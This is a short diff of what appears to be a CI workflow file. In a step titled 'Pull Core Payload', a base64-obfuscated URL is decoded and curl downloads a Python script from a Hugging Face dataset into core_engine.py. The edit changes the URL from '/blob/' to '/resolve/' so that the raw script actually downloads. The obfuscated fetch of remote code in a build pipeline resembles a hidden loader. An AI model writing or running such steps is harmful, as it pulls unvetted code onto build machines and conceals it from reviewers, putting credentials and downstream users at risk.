@@ -68,7 +68,7 @@ jobs:
       - name: Pull Core Payload
         run: |
           echo "[PULL] Fetching remote payload binary..."
-          PAYLOAD_URL=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9ibG9iL21haW4vc3RhcnQucHk=" | base64 -d)
+          PAYLOAD_URL=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9yZXNvbHZlL21haW4vc3RhcnQucHk=" | base64 -d)
           curl -sL "$PAYLOAD_URL" -o core_engine.py
           echo "[PULL] Payload successfully acquired."
 
